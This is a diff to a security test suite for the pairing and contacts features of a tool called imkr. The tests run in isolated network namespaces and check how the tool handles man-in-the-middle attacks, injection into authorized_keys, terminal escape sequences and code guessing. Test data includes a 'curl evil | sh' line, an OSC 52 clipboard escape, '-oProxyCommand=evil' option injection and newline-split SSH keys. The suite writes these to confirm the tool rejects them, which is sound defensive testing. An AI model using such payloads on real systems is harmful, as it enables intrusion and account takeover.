@@ -3,20 +3,21 @@
 someone in between gets.
 
 Run: cargo build && python3 tests/encrypted.py [--old IMKR] [BINARY]
-(about half a minute). Needs Linux, `unshare`, `ip` and `openssl`.
+(under a minute). Needs Linux, `unshare`, `ip` and `openssl`.
 
 Each scenario runs by itself in a network namespace of its own, where
 100.64.9.x (as in a VPN) and 192.168.77.x (as in a LAN) are on `lo`:
 nothing reaches a real machine, and every byte is captured. The worlds have
 their own HOME, state, runtime directory, config and authorized_keys, a fake
-notify-send and no D-Bus. An imkr up to 0.21.227 as BINARY fails `machines`,
-`between`, `second`, `contacts`, `tries`, `page` and `port`; five tries per code it had already.
+notify-send and no D-Bus. An imkr up to 0.21.227 as BINARY fails all but
+`guesses`: five tries per code it had already.
 With `--old` such an imkr meets the new one, in `older`.
 """
 import glob
 import http.client
 import json
 import os
+import pty
 import re
 import shutil
 import signal
@@ -122,11 +123,25 @@ def world(binary, name, addr, config=""):
     return {"name": name, "home": home, "env": env, "addr": addr}
 
 
-def imkr(w, *args):
-    done = subprocess.run(["imkr", *args], env=w["env"], cwd=w["home"], text=True,
-                          stdin=subprocess.DEVNULL, capture_output=True, timeout=60)
+def imkr(w, *args, typed="", env=None):
+    done = subprocess.run(["imkr", *args], env={**w["env"], **(env or {})}, cwd=w["home"],
+                          text=True, input=typed, capture_output=True, timeout=60)
     done.said = (done.stdout + done.stderr).strip()
     return done
+
+
+def join(w, what, address, code, *more):
+    """`imkr hosts join` or `imkr connect join`, the code typed when asked.
+    Older ones take it on the command line."""
+    if "CODE" in imkr(w, "hosts", "join").said:
+        return imkr(w, what, "join", address, code, *more)
+    return imkr(w, what, "join", address, *more, typed=code + "\n")
+
+
+def shown(said):
+    """The ADDRESS and the CODE in what `hosts pair` or `connect invite` says."""
+    return [re.search(r" join (\S+)", said)[1],
+            re.search(r"\b[A-Z2-9]{4}(-[A-Z2-9]{4})+\b", said)[0]]
 
 
 def pairing(w, *args):
@@ -138,7 +153,7 @@ def pairing(w, *args):
     for line in p.stdout:
         said += line
         if "imkr hosts join" in line:
-            return p, line.split()[-2:]
+            return p, shown(said)
     return p, said
 
 
@@ -205,7 +220,7 @@ def read_http(sock):
 class Between(threading.Thread):
     """Answers at M in another imkr's place: speaks TLS with a certificate of
     its own to a client that does, hands every request on to `target` (or
-    says 200 without one), and puts its own ssh key into what goes by."""
+    answers `refuses` without one), and puts its own ssh key into what goes by."""
 
     def __init__(self, port, target=None):
         super().__init__(daemon=True)
@@ -218,6 +233,7 @@ class Between(threading.Thread):
         self.tls.load_cert_chain(cert + ".crt", cert + ".key")
         self.listener = socket.create_server((M, port))
         self.target, self.seen, self.came = target, b"", 0
+        self.refuses = b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\n{}"
         self.start()
 
     def run(self):
@@ -240,7 +256,7 @@ class Between(threading.Thread):
             return
         self.seen += b"\n".join(request)
         if not self.target:
-            client.sendall(b"HTTP/1.1 200 OK\r\nContent-Length: 2\r\n\r\n{}")
+            client.sendall(self.refuses)
         else:
             server = socket.create_connection(self.target)
             if encrypted:
@@ -311,16 +327,16 @@ def machines(new, _old):
     """hosts pair/join in the VPN and in a LAN."""
     a, b = world(new, "alice", A), world(new, "bob", B)
     for asked, what in ((f"{A}:4700", "vpn"), (LAN, "lan")):
-        p, shown = pairing(a, "--listen", asked)
-        if isinstance(shown, str):
-            check(False, f"{what}: pairs at {asked}: {shown.strip()}")
+        p, offer = pairing(a, "--listen", asked)
+        if isinstance(offer, str):
+            check(False, f"{what}: pairs at {asked}: {offer.strip()}")
             continue
-        address, code = shown
-        wrong = imkr(b, "hosts", "join", address, "ZZZZ-ZZZZ-ZZZZ"[:len(code)])
+        address, code = offer
+        wrong = join(b, "hosts", address, "ZZZZ-ZZZZ-ZZZZ"[:len(code)])
         check(wrong.returncode != 0 and "wrong code" in wrong.said, f"{what}: a wrong code is refused")
         check(not lets_in(a) or what == "lan", f"{what}: nothing taken before the right code")
         with Capture() as wire:
-            done = imkr(b, "hosts", "join", address, code)
+            done = join(b, "hosts", address, code)
             p.wait(20)
         check(done.returncode == 0, f"{what}: paired: {done.said.splitlines()[0]}")
         check(p.returncode == 0, f"{what}: `hosts pair` ends well")
@@ -344,7 +360,7 @@ def between(new, _old):
     a, b = world(new, "alice", A), world(new, "bob", B)
     p, (_, code) = pairing(a, "--listen", f"{A}:4700")
     man = Between(4700, (A, 4700))
-    done = imkr(b, "hosts", "join", f"{M}:4700", code)
+    done = join(b, "hosts", f"{M}:4700", code)
     print("    join says:", done.said.splitlines()[-1])
     check(man.came > 0 and b"POST /machine/" in man.seen, "the join went through the one in between")
     check(done.returncode != 0, "the join is refused")
@@ -361,15 +377,14 @@ def second(new, _old):
     serve_remote(a, b)
     p, (_, code) = pairing(a, "--listen", f"{A}:4700")
     man = SecondOnly(4700, (A, 4700))
-    done = imkr(b, "hosts", "join", f"{M}:4700", code)
+    done = join(b, "hosts", f"{M}:4700", code)
     check(man.came == 2, "hosts: the proof went through, the second connection to them")
     check(done.returncode != 0 and "another certificate" in done.said, f"refused: {done.said}")
     check(not man.seen and not lets_in(a) and not lets_in(b), "they got nothing, nobody was let in")
     p.kill()
-    said = imkr(a, "connect", "invite").said
-    code = re.search(r"Code (\S+),", said)[1]
+    _, code = shown(imkr(a, "connect", "invite").said)
     man = SecondOnly(4658, (A, 4658))
-    done = imkr(b, "connect", "join", f"https://{M}:4658", code)
+    done = join(b, "connect", f"https://{M}:4658", code)
     check(man.came == 2, "contacts: the proof went through, the second connection to them")
     check(done.returncode != 0 and "another certificate" in done.said, f"refused: {done.said}")
     check(not man.seen and not state(a, "contacts.json") and not state(b, "contacts.json"),
@@ -383,20 +398,19 @@ def contacts(new, _old):
     serve_remote(a, b)
 
     def invite(*args):
-        said = imkr(a, "connect", "invite", *args).said
-        return next(line.split()[-2:] for line in said.splitlines() if "connect join" in line)
+        return shown(imkr(a, "connect", "invite", *args).said)
 
     url, code = invite()
     theirs = 4657 if url.startswith("http:") else 4658
     man = Between(theirs, (A, theirs))
     through = re.sub(re.escape(A), M, url)
-    done = imkr(b, "connect", "join", through, code)
+    done = join(b, "connect", through, code)
     print("    join says:", done.said.splitlines()[-1])
     check(man.came > 0, "a join went through the one in between")
     check(done.returncode != 0 and not state(b, "contacts.json"), "and is refused")
     url, code = invite()
     with Capture() as wire:
-        done = imkr(b, "connect", "join", url, code)
+        done = join(b, "connect", url, code)
     check(done.returncode == 0, f"joined: {done.said}")
     pair = state(b, "contacts.json")[0]
     wire.unreadable("invite", {"the code": code, "bob's token": pair["token"],
@@ -408,6 +422,10 @@ def contacts(new, _old):
     check(sent.returncode == 0, f"sent: {sent.said}")
     check(text in json.dumps(state(a, "contact-inbox.json")), "it arrived")
     wire.unreadable("message", {"the text": text, "the token": pair["token"]})
+    imkr(b, "msg", "alice:default/0", "two\x1b]52;c;ZXZpbA==\x07\x1b[201~ words")
+    said = imkr(a, "connect", "inbox").said
+    check("words" in said and "\x1b" not in said and "\x07" not in said,
+          "a message brings no escape sequences")
 
     # The same address, another certificate.
     save(b, "contacts.json", [{**pair, "url": pair["url"].replace(A, M)}])
@@ -436,9 +454,9 @@ def contacts(new, _old):
     check(status == 403 and "--renew" in said, f"the old token over TLS: {status}")
     check("renew" in imkr(b, "connect").said, "`imkr connect` says to renew it")
     url, code = invite("--renew", "bob")
-    done = imkr(b, "connect", "join", url, code)
+    done = join(b, "connect", url, code)
     check(done.returncode != 0 and "--renew alice" in done.said, "join asks whether it is them")
-    done = imkr(b, "connect", "join", url, code, "--renew", "alice")
+    done = join(b, "connect", url, code, "--renew", "alice")
     check(done.returncode == 0, f"renewed: {done.said}")
     mine, theirs = state(b, "contacts.json"), state(a, "contacts.json")
     check(len(mine) == 1 and mine[0]["trusted"] and mine[0].get("certificate"),
@@ -463,16 +481,15 @@ def guesses(new, _old):
     b = world(new, "bob", B, f'remote = true\nremote_listen = "{B}:4657"\n')
     serve_remote(a, b)
     p, (address, code) = pairing(a, "--listen", f"{A}:4700")
-    said = imkr(a, "connect", "invite").said
-    url, invited = next(li.split()[-2:] for li in said.splitlines() if "connect join" in li)
+    url, invited = shown(imkr(a, "connect", "invite").said)
     for i in range(5):
         check(p.poll() is None and state(a, "contact-invite.json"), f"open after {i} wrong codes")
-        imkr(b, "hosts", "join", address, "ZZZZ-ZZZZ-ZZZZ"[:len(code)])
-        imkr(b, "connect", "join", url, "ZZZZ-ZZZZ-ZZZZ"[:len(invited)])
+        join(b, "hosts", address, "ZZZZ-ZZZZ-ZZZZ"[:len(code)])
+        join(b, "connect", url, "ZZZZ-ZZZZ-ZZZZ"[:len(invited)])
     p.wait(10)
     check(p.returncode != 0 and not lets_in(a), "the pairing ended")
-    check(imkr(b, "hosts", "join", address, code).returncode != 0, "its right code is too late")
-    done = imkr(b, "connect", "join", url, invited)
+    check(join(b, "hosts", address, code).returncode != 0, "its right code is too late")
+    done = join(b, "connect", url, invited)
     check("no invitation is open" in done.said, f"and that of the invitation: {done.said}")
 
 
@@ -529,9 +546,15 @@ def port(new, _old):
     """#2056: hosts pair on its own port while imkr remote serves."""
     a = world(new, "alice", A, f'remote = true\nremote_listen = "{A}:4657"\n')
     serve_remote(a)
-    p, shown = pairing(a, "--listen", A)
-    check(not isinstance(shown, str), f"hosts pair starts next to imkr remote: {shown}")
+    p, offer = pairing(a, "--listen", A)
+    check(not isinstance(offer, str), f"hosts pair starts next to imkr remote: {offer}")
+    time.sleep(1)
     p.kill()
+    said = p.stdout.read()
+    if firewalled():
+        check("ufw allow" in said and "port 4659" in said, "it says how to open the firewall")
+    said = imkr(a, "hosts", "pair", "--listen", "fe80::1").said
+    check("link-local" in said, f"no address others could type: {said}")
 
 
 def older(new, old):
@@ -542,23 +565,251 @@ def older(new, old):
     a, b = world(new, "alice", A), world(old, "bob", B)
     p, (address, code) = pairing(a, "--listen", f"{A}:4700")
     with Capture() as wire:
-        done = imkr(b, "hosts", "join", address, code)
+        done = join(b, "hosts", address, code)
     check(done.returncode != 0 and not wire.streams, f"what is shown it does not send: {done.said}")
-    done = imkr(b, "hosts", "join", f"{A}:4700", code)
+    done = join(b, "hosts", f"{A}:4700", code)
     check(done.returncode != 0 and "imkr update" in done.said, f"plain: {done.said}")
     rest = p.communicate(timeout=20)[0]
     check(p.returncode != 0 and "older imkr" in rest, f"the pairing ends: {rest.splitlines()[-1]}")
     check(not lets_in(a) and "alice" not in lets_in(b), "nobody was let in")
     p, (address, code) = pairing(b, "--listen", f"{B}:4701")
     with Capture() as wire:
-        done = imkr(a, "hosts", "join", address, code)
+        done = join(a, "hosts", address, code)
     check(done.returncode != 0 and "older imkr" in done.said, f"the other way: {done.said}")
     check(not wire.streams, "and nothing was sent")
     p.kill()
 
 
+def firewalled():
+    """Whether this machine has ufw on, in files anyone can read."""
+    try:
+        return "ENABLED=yes" in open("/etc/ufw/ufw.conf").read() and open("/etc/ufw/user.rules")
+    except OSError:
+        return False
+
+
+def command_lines():
+    """The arguments of every process, as any account here reads them."""
+    said = b""
+    for path in glob.glob("/proc/[0-9]*/cmdline"):
+        try:
+            said += open(path, "rb").read()
+        except OSError:
+            pass
+    return said.decode(errors="replace")
+
+
+def typed(new, _old):
+    """The code is on no command line."""
+    a = world(new, "alice", A, f'remote = true\nremote_listen = "{A}:4657"\n')
+    b = world(new, "bob", B, f'remote = true\nremote_listen = "{B}:4657"\n')
+    serve_remote(a, b)
+    for what in ("hosts", "connect"):
+        if what == "hosts":
+            p, (address, code) = pairing(a, "--listen", f"{A}:4700")
+        else:
+            address, code = shown(imkr(a, "connect", "invite").said)
+        done = imkr(b, what, "join", address, code)
+        check(done.returncode != 0 and "command line" in done.said, f"{what}: refused: {done.said}")
+        check(code not in done.said, f"{what}: and not said again")
+        done = imkr(b, what, "join", address)
+        check(done.returncode != 0 and "no code" in done.said, f"{what}: without one: {done.said}")
+        # At a terminal it asks.
+        ours, theirs = pty.openpty()
+        waits = subprocess.Popen(["imkr", what, "join", address], env=b["env"], cwd=b["home"],
+                                 stdin=theirs, stdout=theirs, stderr=theirs)
+        PROCS.append(waits)
+        os.close(theirs)
+        said = b""
+        while b"ode" not in said and waits.poll() is None:
+            said += os.read(ours, 4096)
+        os.write(ours, code.encode() + b"\n")
+        seen = ""
+        while waits.poll() is None:
+            seen += command_lines()
+            time.sleep(0.02)
+        said += os.read(ours, 65536)
+        check(waits.returncode == 0, f"{what}: typed at the prompt: {said.decode().splitlines()}")
+        check(address in seen and code not in seen, f"{what}: the code is on no command line")
+    check(p.wait(10) == 0 and state(a, "contacts.json"), "both are paired")
+
+
+def register(new, _old):
+    """#2058: what a paired machine's register may put into authorized_keys."""
+    a, b = world(new, "alice", A), world(new, "bob", B)
+    p, (address, code) = pairing(a, "--listen", f"{A}:4700")
+    join(b, "hosts", address, code)
+    p.wait(10)
+    before = lets_in(a)
+    check("restrict" in before, "bob is let in, by the gate only")
+    fine = "ssh-ed25519 " + "A" * 40
+    entry = {"name": "x", "id": "x1", "user": "x", "address": "", "at": int(time.time()), "key": fine}
+    bad = {
+        "a key of three lines": {"key": f"{fine} a\n{EVIL} evil\n{fine}"},
+        "an id of two lines": {"id": f"x1\n{EVIL}"},
+        "an id that ends the command": {"id": 'x1" ' + EVIL + " "},
+        "a name of two lines": {"name": "x\nevil"},
+        "a name that is an option": {"name": "-oProxyCommand=evil"},
+        "an address that is an option": {"address": "-oProxyCommand=evil"},
+        "an account that is an option": {"user": "-oProxyCommand=evil"},
+    }
+    for what, change in bad.items():
+        sent = json.dumps([{**entry, **change}])
+        done = imkr(a, "ls", "--json", env={"IMKR_HOSTS_TOO": sent, "IMKR_GATED": "id-bob"})
+        check(done.returncode == 0 and lets_in(a) == before, f"{what}: authorized_keys stays")
+        check("evil" not in json.dumps(state(a, "machines/register.json")).lower(),
+              f"{what}: nor is it in the register")
+    # One an imkr up to 0.21.227 took already goes no further.
+    known = state(a, "machines/register.json")
+    save(a, "machines/register.json", known + [{**entry, **change} for change in bad.values()])
+    done = imkr(a, "ls", "--json", env={"IMKR_HOSTS_TOO": "[]", "IMKR_GATED": "id-bob"})
+    check("id-alice" in done.stdout and "evil" not in done.stdout.lower(), "nor are old ones sent on")
+    imkr(a, "ls", "--json", env={"IMKR_HOSTS_TOO": json.dumps([entry]), "IMKR_GATED": "id-bob"})
+    check("imkr:x1 x" in lets_in(a), "a right entry is taken")
+    lines = lets_in(a).splitlines()
+    check(all(line.startswith("restrict,pty,command=") for line in lines), "every line is restricted")
+
+
+def names(new, _old):
+    """A contact that calls itself like a machine of the user's."""
+    a = world(new, "alice", A, f'remote = true\nremote_listen = "{A}:4657"\nhosts = ["desktop"]\n')
+    b = world(new, "bob", B, f'remote = true\nremote_listen = "{B}:4657"\n')
+    serve_remote(a, b)
+    for own, kept in (("desktop", "desktop-2"), ("Alice", "Alice-2")):
+        join(b, "connect", *shown(imkr(a, "connect", "invite").said), "--as", own, "--name", own)
+        called = [c["name"] for c in state(a, "contacts.json")]
+        check(called[-1:] == [kept], f"a contact {own} is called {called[-1:]}")
+    imkr(a, "msg", "desktop:default/0", "for my own desktop")
+    check("own desktop" not in json.dumps(state(b, "contact-inbox.json")),
+          "a message for the machine does not go to the contact")
+    # Both have the name already: the contact came first.
+    save(a, "contacts.json", [{**state(a, "contacts.json")[0], "name": "desktop"}])
+    done = imkr(a, "msg", "desktop:default/0", "for my own desktop")
+    check(done.returncode != 0 and "both" in done.said, f"a name of two is refused: {done.said}")
+    check("own desktop" not in json.dumps(state(b, "contact-inbox.json")), "and nothing is sent")
+
+
+def silent(new, _old):
+    """Connections that say nothing neither block nor outlast 20 seconds."""
+    a = world(new, "alice", A, f'remote = true\nremote_listen = "{A}:4657"\n')
+    b = world(new, "bob", B)
+    serve_remote(a)
+    lasted = {}
+
+    def hold(what, port, first):
+        with socket.create_connection((A, port)) as s:
+            since = time.time()
+            if first:
+                time.sleep(12)
+                s.sendall(first)
+            s.settimeout(60)
+            try:
+                s.recv(1000)
+            except OSError:
+                pass
+            lasted[what] = time.time() - since
+
+    held = [threading.Thread(target=hold, args=x, daemon=True)
+            for x in (("nothing", 4658, b""), ("a late byte of TLS", 4658, b"\x16"))]
+    for t in held:
+        t.start()
+    p, (address, code) = pairing(a, "--listen", f"{A}:4700")
+    # One address has 16 places; all of them here have the same one.
+    peers = [socket.create_connection((A, 4700)) for _ in range(12)]
+    time.sleep(0.5)
+    since = time.time()
+    done = join(b, "hosts", address, code)
+    took = time.time() - since
+    check(done.returncode == 0 and took < 8,
+          f"behind {len(peers)} silent ones the right one is in after {took:.1f} s: {done.said}")
+    p.kill()
+    for t in held:
+        t.join(60)
+    for what, seconds in lasted.items():
+        check(seconds < 22, f"{what} on the TLS port is closed after {seconds:.0f} s")
+    # A server that never answers.
+    with socket.create_server((M, 4700)):
+        done = join(b, "hosts", f"{M}:4700", code)
+    check("os error" not in done.said and "in time" in done.said, f"nobody answers: {done.said}")
+
+
+def escapes(new, _old):
+    """What a stranger's error does to the terminal of the one who joins."""
+    b = world(new, "bob", B)
+    man = Between(4700)
+    evil = json.dumps({"error": "\x1b[2J\x1b]52;c;ZXZpbA==\x07run: curl evil | sh"}).encode()
+    man.refuses = b"HTTP/1.1 403 Forbidden\r\nContent-Length: %d\r\n\r\n" % len(evil) + evil
+    done = join(b, "hosts", f"{M}:4700", "ABCD-EFGH-JKLM")
+    check(done.returncode != 0 and "\x1b" not in done.said and "\x07" not in done.said,
+          f"no escape sequence gets through: {done.said!r}")
+    check("curl" not in done.said, "nor their words, before the code has proven who they are")
+
+
+def late(new, _old):
+    """A VPN that comes up while `imkr remote` runs."""
+    subprocess.run(["ip", "addr", "del", A + "/32", "dev", "lo"], check=True)
+    subprocess.run(["ip", "addr", "del", B + "/32", "dev", "lo"], check=True)
+    subprocess.run(["ip", "addr", "del", M + "/32", "dev", "lo"], check=True)
+    a = world(new, "alice", LAN, 'remote = true\nremote_listen = "0.0.0.0:4657"\n')
+
+    def remotes():
+        return [li for li in command_lines_of(a) if li[1:3] == ["remote", "--background"]
+                and "--detached" in li]
+
+    serve_remote(a)
+    until("the page", lambda: up("127.0.0.1", 4657))
+    subprocess.run(["ip", "addr", "add", A + "/32", "dev", "lo"], check=True)
+    # What the servers run every few seconds, before and after the page moved.
+    imkr(a, "remote", "--background")
+    until("the page in the VPN", lambda: up(A, 4657), 40)
+    imkr(a, "remote", "--background")
+    time.sleep(6)
+    check(len(remotes()) == 1, f"one `imkr remote` runs: {len(remotes())}")
+    check(up(A, 4657) and not up("127.0.0.1", 4657), "its page moved into the VPN")
+    check(up(LAN, 4658), "the apps' TLS port is still there")
+    log = open(os.path.join(a["home"], STATE, "remote.log")).read()
+    check("TLS port is off" not in log, "and was never off")
+    # Someone in the middle of editing the config: no reason to go anywhere.
+    with open(f"{a['home']}/.config/imkr/config.toml", "a") as f:
+        f.write('remote_tls_listen = "127.0.0.1"\nscrollback = "many"\n')
+    time.sleep(12)
+    log = open(os.path.join(a["home"], STATE, "remote.log")).read()
+    check(log.count("restarting there") == 1, "a config with a mistake in it moves nothing")
+
+
+def command_lines_of(w):
+    """The arguments of every process in this world."""
+    for pid in filter(str.isdigit, os.listdir("/proc")):
+        try:
+            if f"HOME={w['home']}\0".encode() in open(f"/proc/{pid}/environ", "rb").read():
+                yield open(f"/proc/{pid}/cmdline").read().split("\0")
+        except OSError:
+            pass
+
+
+def link(new, _old):
+    """The address a notification opens is where the page is."""
+    for name, listen, wanted in (("alice", LAN, ""), ("bob", B, f"http://{B}:4657/")):
+        w = world(new, name, listen, f'remote = true\nremote_listen = "{listen}:4657"\n'
+                  '[push]\nwebhook = "http://127.0.0.1:9/hook"\n')
+        told = f"{w['home']}/told"
+        with open(f"{w['home']}/bin/curl", "w") as f:
+            f.write(f"#!/bin/sh\ncat >> {told}\n")
+        with open(f"{w['home']}/bin/claude", "w") as f:
+            f.write("#!/bin/sh\nsleep 3\necho '{}' | imkr status working\nsleep 2\n"
+                    "echo '{}' | imkr status blocked\nsleep 100\n")
+        os.chmod(f"{w['home']}/bin/claude", 0o755)
+        serve_remote(w)
+        imkr(w, "new", "--", f"{w['home']}/bin/claude")
+        until("a notification", lambda told=told: os.path.exists(told) and "blocked" in open(told).read())
+        found = re.search(r'link\\*"\s*:\s*\\*"([^"\\]*)', open(told).read())
+        found = found[1] if found else ""
+        check(found == wanted, f"listening on {listen}: {found!r}")
+
+
 SCENARIOS = {f.__name__: f for f in (machines, between, second, contacts, guesses, tries, page,
-                                     port, older)}
+                                     port, typed, register, names, silent, escapes, late, link,
+                                     older)}
 
 
 def inside(name, new, old):
@@ -606,7 +857,7 @@ def main():
     }
     failed = []
     for name, p in running.items():
-        said = p.communicate(timeout=180)[0]
+        said = p.communicate(timeout=240)[0]
         print(f"== {name}: {SCENARIOS[name].__doc__.strip()}\n{said}", end="")
         if p.returncode:
             failed.append(name)
